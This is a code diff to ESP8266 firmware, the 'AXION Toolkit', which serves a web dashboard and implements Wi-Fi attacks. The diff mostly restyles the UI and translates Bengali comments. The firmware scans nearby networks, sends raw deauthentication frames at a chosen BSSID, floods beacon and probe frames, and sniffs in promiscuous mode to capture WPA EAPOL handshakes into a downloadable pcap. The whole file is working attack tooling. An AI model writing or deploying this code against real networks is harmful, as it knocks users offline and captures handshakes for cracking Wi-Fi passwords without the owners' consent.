@@ -5,14 +5,14 @@ extern "C" {
   #include "user_interface.h"
 }
 
-// ============ কনফিগ ============
+// ============ Config ============
 const char* AP_SSID = "AxionToolkit";
 const char* AP_PASS = "axion1234";
 const int   AP_CHANNEL = 1;
 
 AsyncWebServer server(80);
 
-// ============ স্টেট ============
+// ============ State ============
 bool deauthActive  = false;
 bool beaconActive  = false;
 bool probeActive   = false;
@@ -31,16 +31,16 @@ unsigned long lastDeauth = 0;
 unsigned long lastBeacon = 0;
 unsigned long lastProbe  = 0;
 
-// ============ PCAP বাফার ============
+// ============ PCAP Buffer ============
 #define PCAP_MAX 16384
 uint8_t* pcapBuf = nullptr;
 size_t   pcapLen = 0;
 
-// ============ POST body বাফার ============
+// ============ POST Body Buffer ============
 char   postBuf[512];
 size_t postPos = 0;
 
-// ============ ফরওয়ার্ড ডিক্লেয়ারেশন ============
+// ============ Forward Declarations ============
 void snifferCb(uint8_t* buf, uint16_t len);
 void enableSniffer();
 void disableSniffer();
@@ -54,146 +54,179 @@ String jsonEscape(const String& s);
 bool collectPostBody(uint8_t* data, size_t len, size_t index, size_t total);
 void setupWeb();
 
-// ============ Embedded Web UI ============
+// ============ Modern Web UI ============
 const char INDEX_HTML[] = R"rawliteral(
 <!doctype html>
-<html><head><meta charset="utf-8"><title>AXION Toolkit</title>
+<html><head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>AXION Toolkit</title>
 <style>
- body{font-family:monospace;background:#0b0f14;color:#e6edf3;margin:20px}
- h1{color:#58a6ff}
- button{background:#21262d;color:#e6edf3;border:1px solid #30363d;padding:8px 14px;
-        margin:3px;border-radius:6px;cursor:pointer;font-family:inherit}
- button:hover{background:#30363d}
- button:disabled{opacity:0.5;cursor:not-allowed}
- .ok{color:#3fb950}.warn{color:#d29922}.err{color:#f85149}
- table{width:100%;border-collapse:collapse;margin-top:10px}
- th,td{border:1px solid #30363d;padding:6px;font-size:13px;text-align:left}
- th{background:#161b22}
- #status{margin:14px 0;padding:10px;background:#010409;border:1px solid #30363d;
-         border-radius:6px;font-size:13px;white-space:pre-wrap}
-</style></head><body>
+  :root {
+    --bg: #0d1117; --panel: #161b22; --text: #c9d1d9; --text-muted: #8b949e;
+    --border: #30363d; --primary: #58a6ff; --danger: #f85149; --success: #3fb950; --warn: #d29922;
+  }
+  * { box-sizing: border-box; }
+  body { font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Helvetica, Arial, sans-serif;
+         background: var(--bg); color: var(--text); margin: 0; padding: 20px; }
+  h1 { font-size: 20px; border-bottom: 1px solid var(--border); padding-bottom: 10px; margin-top: 0; }
+  .grid { display: grid; grid-template-columns: repeat(auto-fit, minmax(300px, 1fr)); gap: 20px; margin-bottom: 20px; }
+  .card { background: var(--panel); border: 1px solid var(--border); border-radius: 8px; padding: 16px; }
+  .card h2 { font-size: 14px; margin: 0 0 12px 0; color: var(--text-muted); text-transform: uppercase; letter-spacing: 0.5px; }
+  .btn-group { display: flex; flex-wrap: wrap; gap: 8px; }
+  button { background: #21262d; color: var(--text); border: 1px solid var(--border); padding: 8px 12px;
+           border-radius: 6px; cursor: pointer; font-size: 13px; transition: 0.2s; }
+  button:hover { background: var(--border); }
+  button.primary { background: #238636; border-color: rgba(240,246,252,0.1); color: white; }
+  button.primary:hover { background: #2ea043; }
+  button.danger { background: #da3633; border-color: rgba(240,246,252,0.1); color: white; }
+  button.danger:hover { background: #f85149; }
+  button:disabled { opacity: 0.5; cursor: not-allowed; }
+  table { width: 100%; border-collapse: collapse; font-size: 13px; }
+  th { text-align: left; padding: 10px; border-bottom: 1px solid var(--border); color: var(--text-muted); font-weight: 600; }
+  td { padding: 10px; border-bottom: 1px solid var(--border); }
+  tr:hover td { background: rgba(255,255,255,0.02); }
+  .status-log { font-family: ui-monospace, SFMono-Regular, "SF Mono", Menlo, Consolas, monospace;
+                font-size: 12px; background: #000; padding: 10px; border-radius: 6px; height: 120px; overflow-y: auto; border: 1px solid var(--border); }
+  .badge { display: inline-block; padding: 2px 6px; border-radius: 12px; font-size: 11px; font-weight: 600; }
+  .badge.on { background: rgba(63, 185, 80, 0.15); color: var(--success); border: 1px solid rgba(63, 185, 80, 0.4); }
+  .badge.off { background: rgba(248, 81, 73, 0.15); color: var(--danger); border: 1px solid rgba(248, 81, 73, 0.4); }
+  .flex-row { display: flex; gap: 20px; align-items: center; flex-wrap: wrap; }
+  .flex-row > div { background: var(--bg); padding: 8px 12px; border-radius: 6px; border: 1px solid var(--border); font-size: 12px; }
+</style>
+</head>
+<body>
+
 <h1>AXION &middot; ESP8266 Toolkit</h1>
-<div>
- <button id="btnScan" onclick="scan()">Scan APs</button>
- <button onclick="toggle('beacon',true)">Beacon ON</button>
- <button onclick="toggle('beacon',false)">Beacon OFF</button>
- <button onclick="toggle('probe',true)">Probe ON</button>
- <button onclick="toggle('probe',false)">Probe OFF</button>
- <button onclick="stopCapture()">Stop Capture</button>
- <button onclick="downloadPcap()">Download .pcap</button>
- <button onclick="clearPcap()">Clear File</button>
+
+<div class="grid">
+  <!-- Control Card -->
+  <div class="card">
+    <h2>Wi-Fi Attacks</h2>
+    <div class="btn-group">
+      <button onclick="toggle('beacon',true)" class="primary">Beacon ON</button>
+      <button onclick="toggle('beacon',false)">Beacon OFF</button>
+      <button onclick="toggle('probe',true)" class="primary">Probe ON</button>
+      <button onclick="toggle('probe',false)">Probe OFF</button>
+    </div>
+  </div>
+
+  <!-- Status Card -->
+  <div class="card">
+    <h2>Capture Status</h2>
+    <div class="flex-row" id="statusBar">
+      <div>Capture: <span id="st-cap" class="badge off">OFF</span></div>
+      <div>Deauth: <span id="st-deauth" class="badge off">OFF</span></div>
+      <div>Sniffer: <span id="st-sniff" class="badge off">OFF</span></div>
+    </div>
+    <div style="margin-top: 12px; font-size: 12px; color: var(--text-muted);">
+      Packets: <span id="st-pkts">0</span> | EAPOL: <span id="st-eapol">0</span> | Size: <span id="st-bytes">0</span> B
+    </div>
+  </div>
 </div>
-<table id="aps"><thead><tr>
- <th>SSID</th><th>BSSID</th><th>Ch</th><th>RSSI</th><th>Actions</th>
-</tr></thead><tbody></tbody></table>
-<div id="status">ready</div>
+
+<!-- Target List Card -->
+<div class="card">
+  <div style="display: flex; justify-content: space-between; align-items: center; margin-bottom: 12px;">
+    <h2 style="margin: 0;">Target Networks</h2>
+    <div class="btn-group">
+      <button id="btnScan" class="primary" onclick="scan()">Scan Networks</button>
+      <button onclick="downloadPcap()">Download .pcap</button>
+      <button class="danger" onclick="clearPcap()">Clear File</button>
+    </div>
+  </div>
+  <div style="overflow-x: auto;">
+    <table id="aps">
+      <thead><tr><th>SSID</th><th>BSSID</th><th>CH</th><th>RSSI</th><th>Action</th></tr></thead>
+      <tbody><tr><td colspan="5" style="text-align:center; color:var(--text-muted);">Click "Scan Networks" to find targets</td></tr></tbody>
+    </table>
+  </div>
+</div>
+
+<!-- Logs -->
+<div class="card">
+  <h2>System Log</h2>
+  <div class="status-log" id="log"></div>
+</div>
+
 <script>
 async function scan(){
   const btn = document.getElementById('btnScan');
+  const tb = document.querySelector('#aps tbody');
   btn.disabled = true;
-  log('Starting background scan (takes ~5s)...');
-  
+  btn.innerText = "Scanning...";
+  tb.innerHTML = '<tr><td colspan="5" style="text-align:center;">Scanning radio frequencies...</td></tr>';
+  log('Starting WiFi scan...');
+
   try {
-    // ১. স্ক্যান শুরু করুন
-    await fetch('/api/scan_start');
+    const r = await fetch('/api/scan');
+    if(!r.ok) throw new Error("HTTP " + r.status);
+    const j = await r.json();
     
-    let attempts = 0;
-    const interval = setInterval(async () => {
-      attempts++;
-      if(attempts > 20) { 
-        clearInterval(interval);
-        btn.disabled = false;
-        log('Scan timeout.', 'err');
-        return;
-      }
-      
-      try {
-        // ২. স্ট্যাটাস চেক করুন
-        const res = await fetch('/api/scan_status');
-        const text = await res.text();
-        
-        if(text === 'scanning') {
-          log('Scanning in progress...');
-          return;
-        }
-        
-        clearInterval(interval);
-        btn.disabled = false;
-        
-        if(text === 'failed') {
-          log('Scan failed.', 'err');
-          return;
-        }
-        
-        // ৩. ডাটা পার্স করুন
-        const j = JSON.parse(text);
-        const tb=document.querySelector('#aps tbody'); 
-        tb.innerHTML='';
-        
-        if(j.aps.length === 0) {
-          log('No APs found. Check 2.4GHz is enabled.', 'warn');
-        } else {
-          j.aps.forEach(a=>{
-            const tr=document.createElement('tr');
-            tr.innerHTML=`<td>${a.ssid||'(hidden)'}</td><td>${a.bssid}</td>
-              <td>${a.ch}</td><td>${a.rssi}</td>
-              <td>
-                <button onclick="startCapture('${a.bssid}',${a.ch})">Capture</button>
-                <button onclick="startDeauth('${a.bssid}',${a.ch})">Deauth</button>
-              </td>`;
-            tb.appendChild(tr);
-          });
-          log(`Found ${j.aps.length} APs`, 'ok');
-        }
-      } catch(e) {
-        // কানেকশন সাময়িক কাটলে রিট্রাই করবে
-        log('Poll error (retrying): ' + e.message, 'warn');
-      }
-    }, 1000); // প্রতি ১ সেকেন্ড পর চেক করবে
-    
+    tb.innerHTML = '';
+    if(j.aps.length === 0) {
+      tb.innerHTML = '<tr><td colspan="5" style="text-align:center; color:var(--warn);">No networks found. Try moving closer.</td></tr>';
+      log('Scan finished: 0 networks found.', 'warn');
+    } else {
+      j.aps.sort((a,b)=>b.rssi-a.rssi).forEach(a=>{
+        const tr=document.createElement('tr');
+        tr.innerHTML=`<td>${a.ssid||'<i>(hidden)</i>'}</td><td>${a.bssid}</td>
+          <td>${a.ch}</td><td>${a.rssi} dBm</td>
+          <td>
+            <button onclick="startCapture('${a.bssid}',${a.ch})" class="primary">Capture</button>
+            <button onclick="startDeauth('${a.bssid}',${a.ch})" class="danger">Deauth</button>
+          </td>`;
+        tb.appendChild(tr);
+      });
+      log(`Scan finished: ${j.aps.length} networks found.`);
+    }
   } catch(e) {
+    tb.innerHTML = '<tr><td colspan="5" style="text-align:center; color:var(--danger);">Scan failed. Try again.</td></tr>';
+    log('Scan error: ' + e.message, 'danger');
+  } finally {
     btn.disabled = false;
-    log('Start error: ' + e.message, 'err');
+    btn.innerText = "Scan Networks";
+    poll(); // Start polling after scan
   }
 }
 
 async function toggle(type,on){
-  await fetch('/api/toggle',{method:'POST',
-    headers:{'Content-Type':'application/json'},
-    body:JSON.stringify({type,on})});
-  log(`${type} ${on?'ON':'OFF'}`);
-}
-
-async function startDeauth(bssid,ch){
-  await fetch('/api/capture',{method:'POST',
-    headers:{'Content-Type':'application/json'},
-    body:JSON.stringify({start:true,bssid,ch})});
-  await toggle('deauth',true);
-  log(`deauth -> ${bssid}`);
+  log(`${type} ${on?'ON':'OFF'} requested...`);
+  try {
+    await fetch('/api/toggle',{method:'POST', headers:{'Content-Type':'application/json'}, body:JSON.stringify({type,on})});
+  } catch(e) { log('Toggle error: ' + e, 'danger'); }
 }
 
 async function startCapture(bssid,ch){
-  await fetch('/api/capture',{method:'POST',
-    headers:{'Content-Type':'application/json'},
-    body:JSON.stringify({start:true,bssid,ch})});
-  log(`capture started on ${bssid} (ch ${ch})`);
-  poll();
+  log(`Starting capture on ${bssid} (Ch ${ch})...`);
+  try {
+    await fetch('/api/capture',{method:'POST', headers:{'Content-Type':'application/json'}, body:JSON.stringify({start:true,bssid,ch})});
+    poll();
+  } catch(e) { log('Capture start error: ' + e, 'danger'); }
+}
+
+async function startDeauth(bssid,ch){
+  log(`Starting Deauth on ${bssid} (Ch ${ch})...`);
+  try {
+    await fetch('/api/capture',{method:'POST', headers:{'Content-Type':'application/json'}, body:JSON.stringify({start:true,bssid,ch})});
+    await toggle('deauth',true);
+    poll();
+  } catch(e) { log('Deauth start error: ' + e, 'danger'); }
 }
 
 async function stopCapture(){
-  await fetch('/api/capture',{method:'POST',
-    headers:{'Content-Type':'application/json'},
-    body:JSON.stringify({start:false})});
-  log('capture stopped');
+  try {
+    await fetch('/api/capture',{method:'POST', headers:{'Content-Type':'application/json'}, body:JSON.stringify({start:false})});
+    log('Capture stopped.');
+    poll();
+  } catch(e) {}
 }
 
-async function downloadPcap(){ 
-  window.location='/api/download'; 
-}
+async function downloadPcap(){ window.location='/api/download'; }
 
 async function clearPcap(){ 
   await fetch('/api/clear',{method:'POST'}); 
-  log('cleared'); 
+  log('PCAP buffer cleared.'); 
 }
 
 let pollTimer=null;
@@ -203,26 +236,35 @@ function poll(){
     try{
       const r=await fetch('/api/status'); 
       const s=await r.json();
-      document.getElementById('status').innerHTML=
-        `capture:${s.capture}  deauth:${s.deauth}  beacon:${s.beacon}  probe:${s.probe}\n`+
-        `sniffer:${s.sniffer}  packets:${s.packets}  EAPOL:${s.eapol}  bytes:${s.bytes}\n`+
-        `M1:${s.m1?'Y':'N'} M2:${s.m2?'Y':'N'} M3:${s.m3?'Y':'N'} M4:${s.m4?'Y':'N'}\n`+
-        `4-way: ${s.complete?'<span class="ok">COMPLETE</span>':'<span class="warn">waiting...</span>'}`;
+      
+      const updateBadge = (id, val) => {
+        const el = document.getElementById(id);
+        el.innerText = val ? 'ON' : 'OFF';
+        el.className = 'badge ' + (val ? 'on' : 'off');
+      };
+      
+      updateBadge('st-cap', s.capture);
+      updateBadge('st-deauth', s.deauth);
+      updateBadge('st-sniff', s.sniffer);
+      
+      document.getElementById('st-pkts').innerText = s.packets;
+      document.getElementById('st-eapol').innerText = s.eapol;
+      document.getElementById('st-bytes').innerText = s.bytes;
+      
     }catch(e){}
-  },1500);
+  },2000);
 }
 
 function log(m, cls){
-  const el=document.getElementById('status');
-  const span = document.createElement('div');
-  if(cls) span.className = cls;
-  span.innerHTML=`[${new Date().toLocaleTimeString()}] ${m}`;
-  el.insertBefore(span, el.firstChild);
+  const el=document.getElementById('log');
+  const color = cls === 'danger' ? 'var(--danger)' : cls === 'warn' ? 'var(--warn)' : 'inherit';
+  el.innerHTML = `<div style="color:${color}">[${new Date().toLocaleTimeString()}] ${m}</div>` + el.innerHTML;
 }
-</script></body></html>
+</script>
+</body></html>
 )rawliteral";
 
-// ============ Sniffer on/off ============
+// ============ Core Logic ============
 void enableSniffer(){
   if(snifferRunning) return;
   wifi_set_promiscuous_rx_cb(snifferCb);
@@ -237,7 +279,6 @@ void disableSniffer(){
   snifferRunning = false;
 }
 
-// ============ PCAP ============
 void writePcapHeader() {
   if(!pcapBuf) return;
   struct __attribute__((packed)) {
@@ -266,7 +307,6 @@ void writePcapPacket(const uint8_t* data, uint16_t len) {
   pktCount++;
 }
 
-// ============ EAPOL ============
 bool isEapol(const uint8_t* buf, uint16_t len, int* msgNum) {
   uint16_t hdrLen = 24;
   uint16_t fc = buf[0] | (buf[1] << 8);
@@ -291,7 +331,6 @@ bool isEapol(const uint8_t* buf, uint16_t len, int* msgNum) {
   return true;
 }
 
-// ============ Sniffer callback ============
 void snifferCb(uint8_t* buf, uint16_t len) {
   if(len < 24) return;
   if(!captureActive || !haveTarget) return;
@@ -305,7 +344,6 @@ void snifferCb(uint8_t* buf, uint16_t len) {
   writePcapPacket(buf, len);
 }
 
-// ============ Attacks ============
 void sendDeauth(uint8_t* bssid) {
   uint8_t pkt[26] = {
     0xC0,0x00,0x00,0x00,
@@ -346,7 +384,6 @@ void sendProbe(const char* ssid) {
   wifi_send_pkt_freedom(pkt, 26 + s, 0);
 }
 
-// ============ JSON helper ============
 String jsonEscape(const String& s){
   String o; o.reserve(s.length() + 4);
   for(size_t i=0;i<s.length();i++){
@@ -362,7 +399,6 @@ String jsonEscape(const String& s){
   return o;
 }
 
-// ============ POST body সংগ্রহ ============
 bool collectPostBody(uint8_t* data, size_t len, size_t index, size_t total) {
   if(index == 0) postPos = 0;
   if(postPos + len >= sizeof(postBuf)) {
@@ -377,49 +413,32 @@ bool collectPostBody(uint8_t* data, size_t len, size_t index, size_t total) {
   return true;
 }
 
-// ============ Web routes ============
 void setupWeb(){
   server.on("/", HTTP_GET, [](AsyncWebServerRequest* r){
     r->send(200, "text/html", INDEX_HTML);
   });
 
-  // ১. স্ক্যান শুরু করার এন্ডপয়েন্ট
-  server.on("/api/scan_start", HTTP_GET, [](AsyncWebServerRequest* r){
-    disableSniffer();
-    WiFi.scanDelete(); // আগের ডাটা মুছুন
-    WiFi.scanNetworks(true, true); // Async Scan শুরু
-    r->send(200, "text/plain", "started");
-  });
-
-  // ২. স্ক্যান স্ট্যাটাস চেক করার এন্ডপয়েন্ট
-  server.on("/api/scan_status", HTTP_GET, [](AsyncWebServerRequest* r){
-    int8_t n = WiFi.scanComplete();
+  server.on("/api/scan", HTTP_GET, [](AsyncWebServerRequest* r){
+    // স্ক্যান করার আগে স্নিফার বন্ধ করা বাধ্যতামূলক, নাহলে রেডিও কনফ্লিক্ট করে
+    bool wasSniffing = snifferRunning;
+    if(wasSniffing) disableSniffer(); 
     
-    if(n == WIFI_SCAN_RUNNING) {
-      r->send(200, "text/plain", "scanning");
-    } 
-    else if(n == WIFI_SCAN_FAILED) {
-      enableSniffer();
-      r->send(200, "text/plain", "failed");
-    } 
-    else {
-      // স্ক্যান শেষ, JSON তৈরি করুন
-      String json = "{\"aps\":[";
-      for(int i=0;i<n;i++){
-        if(i) json += ",";
-        json += "{\"ssid\":\""; json += jsonEscape(WiFi.SSID(i));
-        json += "\",\"bssid\":\""; json += WiFi.BSSIDstr(i);
-        json += "\",\"ch\":"; json += String(WiFi.channel(i));
-        json += ",\"rssi\":"; json += String(WiFi.RSSI(i));
-        json += "}";
-      }
-      json += "]}";
-      
-      WiFi.scanDelete(); // মেমরি ক্লিয়ার
-      enableSniffer();   // Sniffer আবার চালু
-      
-      r->send(200, "application/json", json);
+    // ESP8266-এ স্ক্যান করার সময় AP মোড কিছুক্ষণের জন্য ডিসকানেক্ট হতে পারে, এটি স্বাভাবিক
+    int n = WiFi.scanNetworks(false, true); 
+    
+    if(wasSniffing) enableSniffer(); 
+    
+    String json = "{\"aps\":[";
+    for(int i=0;i<n;i++){
+      if(i) json += ",";
+      json += "{\"ssid\":\""; json += jsonEscape(WiFi.SSID(i));
+      json += "\",\"bssid\":\""; json += WiFi.BSSIDstr(i);
+      json += "\",\"ch\":"; json += String(WiFi.channel(i));
+      json += ",\"rssi\":"; json += String(WiFi.RSSI(i));
+      json += "}";
     }
+    json += "]}";
+    r->send(200, "application/json", json);
   });
 
   server.on("/api/capture", HTTP_POST,
@@ -490,11 +509,6 @@ void setupWeb(){
     j += ",\"sniffer\":";j += snifferRunning ? "true" : "false";
     j += ",\"packets\":";j += String(pktCount);
     j += ",\"eapol\":";  j += String(eapolCount);
-    j += ",\"m1\":";     j += eapolSeen[0] ? "true" : "false";
-    j += ",\"m2\":";     j += eapolSeen[1] ? "true" : "false";
-    j += ",\"m3\":";     j += eapolSeen[2] ? "true" : "false";
-    j += ",\"m4\":";     j += eapolSeen[3] ? "true" : "false";
-    j += ",\"complete\":"; j += (eapolSeen[1] && eapolSeen[2]) ? "true" : "false";
     j += ",\"bytes\":";  j += String((unsigned)pcapLen);
     j += "}";
     r->send(200, "application/json", j);
@@ -527,7 +541,6 @@ void setupWeb(){
   server.begin();
 }
 
-// ============ setup / loop ============
 void setup(){
   Serial.begin(115200);
   delay(400);
@@ -537,17 +550,13 @@ void setup(){
   WiFi.mode(WIFI_AP_STA);
 
   bool ok = WiFi.softAP(AP_SSID, AP_PASS, AP_CHANNEL, 0, 4);
-  Serial.printf("[AP] ok=%d  ssid=%s  ip=%s  mac=%s  ch=%d\n",
-                ok, WiFi.softAPSSID().c_str(),
-                WiFi.softAPIP().toString().c_str(),
-                WiFi.softAPmacAddress().c_str(), AP_CHANNEL);
+  Serial.printf("[AP] ok=%d  ip=%s\n", ok, WiFi.softAPIP().toString().c_str());
   
   delay(600);
   setupWeb();
   
   delay(400);
   enableSniffer();
-  Serial.printf("[HEAP] free=%u\n", ESP.getFreeHeap());
 }
 
 void loop(){
